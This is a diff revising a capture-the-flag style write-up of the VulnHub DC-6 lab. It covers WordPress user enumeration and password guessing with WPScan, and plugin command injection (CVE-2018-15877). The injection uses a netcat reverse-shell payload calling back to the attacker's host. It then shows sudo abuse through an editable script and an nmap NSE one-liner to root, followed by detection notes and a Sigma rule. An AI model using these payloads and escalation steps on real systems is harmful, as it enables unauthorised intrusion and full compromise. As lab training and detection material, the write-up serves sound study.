@@ -1,10 +1,10 @@
 ---
-title: "VulnHub DC-6: WordPress Credential Stuffing to Root via nmap NSE and NOPASSWD tar"
-attack: [T1595.001, T1190, T1110.002, T1078, T1059.004, T1068, T1552.001]
-tools: [arp-scan, nmap, wpscan, searchsploit, ssh]
+title: "DC-6: WordPress Password Guessing to Root via a Writable Script and Sudo Nmap"
+attack: [T1595.001, T1595.002, T1110.001, T1078, T1190, T1059.004, T1552.001, T1548.003]
+tools: [netdiscover, Nmap, WPScan, SearchSploit, netcat, SSH]
 ---
 
-# VulnHub DC-6: WordPress Credential Stuffing to Root via nmap NSE and NOPASSWD tar
+# DC-6: WordPress Password Guessing to Root via a Writable Script and Sudo Nmap
 
 ## Objective
 
@@ -13,90 +13,67 @@ against my own Kali attack box. One flag, root required.
 
 ## What I did
 
-1. Host discovery and a full scan:
+1. Found the target with a netdiscover ARP scan, then ran a service scan (`-A` covers Nmap's 1,000 most common ports):
    ```
-   arp-scan -l
    nmap -A dc-6
    ```
-   Two ports: 22/tcp (OpenSSH 7.4p1) and 80/tcp (Apache 2.4.25), which redirected to a virtual
-   host, `wordy`. Added `192.168.56.118 wordy` to `/etc/hosts`.
+   Two ports: 22 (OpenSSH 7.4p1) and 80 (Apache 2.4.25), which redirected to `http://wordy/`. Added `192.168.56.118 wordy` to `/etc/hosts`.
 
-2. The site is a WordPress install ("Wordy"). Ran WPScan for plugins, themes and users:
+2. The site is a WordPress install called "Wordy". Ran WPScan for plugins, themes and users:
    ```
    wpscan --url http://wordy/ --enumerate p --enumerate t --enumerate u
    ```
-   Five users enumerated: `admin`, `graham`, `mark`, `sarah`, `jens`.
+   It found five users: `admin`, `graham`, `mark`, `sarah` and `jens`.
 
-3. Built a small password list by filtering `rockyou.txt` for a pattern the box hints at
-   (`k01`-style passwords), and ran WPScan's own password-attack mode against all five usernames:
+3. Built a smaller password list by keeping only the `rockyou.txt` entries that contain `k01`, then ran WPScan's password attack against all five users:
    ```
+   cat /usr/share/wordlists/rockyou.txt | grep k01 > passwords.txt
    wpscan --url http://wordy/ -U users.txt -P passwords.txt
    ```
-   One valid combination came back: `mark`, cracked from the `k01`-pattern wordlist.
+   It found one valid login, `mark`, in three minutes and about 12,500 requests.
 
-4. Logged into `/wp-admin` as `mark`. The dashboard includes a **Plainview Activity Monitor**
-   plugin, which exposes an admin-only "IP tools" page (Lookup/Convert) under **Activity Monitor →
-   Tools**.
+4. Logged in to WordPress as `mark`. The dashboard includes the **Plainview Activity Monitor** plugin, whose **Tools** tab has an "IP tools" form with Convert and Lookup buttons.
 
-5. Plainview Activity Monitor 20161228 is vulnerable to authenticated OS command injection
-   (CVE-2018-15877) — the `ip` field passed to the Lookup action is not sanitised:
+5. SearchSploit listed an authenticated command injection for this plugin (CVE-2018-15877, EDB-45274): the `ip` field used by Lookup isn't sanitised. I first copied the public HTML proof of concept and adapted it as `shell.html`, then typed the payload straight into the plugin's own form:
    ```
-   searchsploit -m 45274
+   google.fr|nc 192.168.56.102 4444 -e /bin/bash
    ```
-   Built a minimal PoC HTML form locally (`shell.html`) reproducing the exploit's hidden-field
-   payload, pointed at the live Wordy install and a reverse-shell one-liner in the `ip` field,
-   then opened it in Firefox and clicked **Submit request**.
 
-6. Caught a reverse shell as `www-data`, confirmed with `whoami`/`id`.
+6. Pressing **Lookup** gave me a reverse shell as `www-data` on my netcat listener.
 
-7. Enumeration as `www-data`: `/home` listed four users (`graham`, `jens`, `mark`, `sarah`). A
-   `su graham` attempt using the same `k01`-pattern password style as the WordPress credential
-   succeeded, after finding a plaintext hint — `graham`'s own "things to do" note under
-   `/home/mark/stuff/` recorded the exact password used when his account was created.
+7. Explored `/home` as `www-data`. A first `su graham` failed because I had the password wrong. The note `/home/mark/stuff/things-to-do.txt` recorded a new user, `graham`, together with the password.
 
-8. SSH'd in directly as `graham` with that recovered password, then `sudo -l`:
+8. Logged in as `graham` over SSH from the `www-data` shell and ran `sudo -l`:
    ```
    User graham may run the following commands on dc-6:
        (jens) NOPASSWD: /home/jens/backups.sh
    ```
-   `sudo -u jens /home/jens/backups.sh` is runnable with no password. The script
-   (`tar -czf backups.tar.gz /var/www/html`) itself failed on permissions, but it's a script
-   **graham can edit** (world-writable), and `sudo` lets him run it as `jens` — a classic
-   writable-script-run-as-another-user escalation.
+   `graham` could also edit that script, so he could run any command as `jens`.
 
-9. Edited `/home/jens/backups.sh` to drop the `tar` line and instead launch `/bin/bash`, then ran
-   it via `sudo -u jens`, landing a shell as `jens`. `sudo -l` as `jens`:
+9. Added `/bin/bash` as a new last line of `/home/jens/backups.sh` and ran it with `sudo -u jens /home/jens/backups.sh`. The original `tar` line failed with "Permission denied", then the new line gave me a shell as `jens`. `sudo -l` as `jens`:
    ```
    User jens may run the following commands on dc-6:
        (root) NOPASSWD: /usr/bin/nmap
    ```
 
-10. nmap's interactive/scripting mode is a well-known `sudo` escalation vector: nmap can load and
-    execute an NSE (Nmap Scripting Engine) script, and a script can shell out via `os.execute()`.
-    Wrote a one-line NSE script that just executes `/bin/sh`, then ran it as root:
+10. Nmap can run scripts through the Nmap Scripting Engine (NSE), and those scripts can start other programs. Wrote a one-line script and ran it as root:
     ```
     echo "os.execute('/bin/sh')" > /tmp/root.nse
     sudo nmap --script=/tmp/root.nse
     ```
-    This dropped straight into a root shell.
+    This went straight to a root shell, confirmed with `whoami`.
 
-11. Confirmed root: `whoami` → `root`, then `cd /root && cat theflag.txt` — the box's own
-    congratulations banner, no `flag{}`-style token to capture.
+11. Read `/root/theflag.txt`, the box's own congratulations message.
 
 ## What I found
 
-A four-stage privilege-escalation chain, each step reusing a weakness from the one before:
+Each step relied on a weakness left by the one before:
 
-- WordPress credentials were reused from a predictable, pattern-based password scheme across the
-  whole box — the same style of password was good for the `mark` WordPress account, `graham`'s
-  Linux account, and was documented in plaintext in `graham`'s own notes.
-- The Plainview Activity Monitor plugin's authenticated command injection (CVE-2018-15877) gave
-  unauthenticated-equivalent RCE the moment any admin credential was recovered.
-- A `sudo` rule let `graham` run a world-writable script as `jens` — editing the script is
-  equivalent to running anything as `jens`.
-- A `sudo` rule let `jens` run `nmap` as root with no restriction on `--script`, which is a
-  textbook arbitrary-code-execution-as-root primitive (nmap's NSE scripting is Turing-complete
-  Lua with shell-out capability).
+- `mark`'s WordPress password was in a public wordlist, and nothing slowed down about 12,500 attempts.
+- The Plainview Activity Monitor plugin had a known command injection (CVE-2018-15877), which gave authenticated RCE once I had a login.
+- `graham`'s Linux password was written in plain text in a note in `mark`'s home directory, readable by the web server account.
+- A `sudo` rule let `graham` run a script as `jens`, and `graham` could edit that script. That is the same as letting him run anything as `jens`.
+- A `sudo` rule let `jens` run `nmap` as root. NSE scripts can start other programs, so this is full root access.
 
 ## How I found it
 
@@ -140,34 +117,29 @@ A four-stage privilege-escalation chain, each step reusing a weakness from the o
 ![root shell confirmed, flag read](images/dc6/30.png)
 ![root shell session, confirming flag contents](images/dc6/31.png)
 
+## Mistakes and corrections
+
+- **Wrong password for `graham`.** My first `su graham` failed with "Authentication failure" because the password I typed didn't match the one in the note. It worked over SSH once I had copied it correctly.
+- **A broken link in my exploit form.** The address in `shell.html` had spaces where the plugin's page name needs underscores (`plainview_activity_monitor`). Using the plugin's own form was simpler and it worked.
+
 ## Detection
 
-- **WordPress credential attack:** WPScan's distinctive user-agent string and a burst of
-  `wp-login.php` `POST` requests cycling many passwords against a fixed set of usernames from one
-  source IP — the Activity Monitor plugin's own log captured this clearly, including the scanner's
-  user-agent, and a SIEM correlation rule on login-failure rate per source would catch it without
-  needing the plugin at all.
-- **Plainview Activity Monitor RCE (CVE-2018-15877):** a `POST` to
-  `wp-admin/admin.php?page=plainview_activity_monitor&tab=activity_tools` with an `ip` parameter
-  containing shell metacharacters or a piped command is unambiguous and specific to this CVE.
-- **Reverse shell spawn:** `www-data` spawning a shell process — the same process-tree signature
-  seen throughout this series.
-- **Writable-script-as-another-user escalation:** a `sudo` rule permitting one low-privilege user
-  to run a script as a *different* low-privilege user is itself the finding — a periodic `sudo -l`
-  / sudoers audit, combined with ensuring any script named in a sudoers rule isn't writable by the
-  grantee, closes this off entirely.
-- **nmap NSE privilege escalation:** `sudo nmap --script=...` loading a script from a
-  world-writable or user-controlled path, immediately followed by a shell spawning as root inside
-  the `nmap` process tree, is a high-fidelity signal specific to this well-known sudo-rule misuse
-  pattern (GTFOBins' entry for `nmap`).
+- **WordPress password attack:** a burst of failed logins from one source across a fixed set of usernames. The Activity Monitor plugin's own log recorded it clearly, including the `WPScan` User-Agent. An attacker can change the User-Agent, so the failure rate per source is the more reliable signal.
+- **Plugin command injection (CVE-2018-15877):** a `POST` to `wp-admin/admin.php?page=plainview_activity_monitor&tab=activity_tools` with an `ip` value that contains `|`, `;` or a command name. The value is in the POST body, so this needs a WAF or application logging.
+- **Reverse shell:** `www-data` starting `nc` or a shell.
+- **Editable script in a sudo rule:** compare every script named in sudoers with its file permissions. The user who may run it must not be able to change it.
+- **Nmap escalation:** `sudo nmap --script=` with a script from `/tmp` or a home directory, followed by a shell under the `nmap` process.
 
-A minimal Sigma rule for the nmap NSE privilege escalation:
+Example Sigma rule for the Nmap escalation. The syntax has been checked with `sigma check`, but I haven't tested it against real logs.
 
 ```yaml
-title: Nmap Spawning a Shell via Sudo
+title: Shell Spawned by Nmap
+id: df9c98c6-7486-4dfa-80da-24eb1929113a
 status: experimental
-description: Detects nmap, run via sudo, spawning an interactive shell as root — consistent
-    with GTFOBins-style sudo-rule abuse through the Nmap Scripting Engine.
+description: Detects nmap starting a shell, as in abuse of a sudo rule through the Nmap Scripting Engine.
+tags:
+    - attack.privilege-escalation
+    - attack.t1548.003
 logsource:
     category: process_creation
     product: linux
@@ -177,13 +149,13 @@ detection:
         Image|endswith:
             - '/sh'
             - '/bash'
+            - '/dash'
     condition: selection
 falsepositives:
-    - Legitimate NSE scripts that intentionally shell out (should be allow-listed by script path)
+    - NSE scripts that run a shell on purpose (allow-list them by script path)
 level: high
 ```
 
 ## Tools used
 
-arp-scan, nmap (recon and, later, as the privesc vector itself), wpscan, searchsploit, a hand-built
-HTML exploit form, netcat, ssh, nano.
+netdiscover, Nmap (for recon and later for the escalation), WPScan, SearchSploit, netcat, SSH and nano.
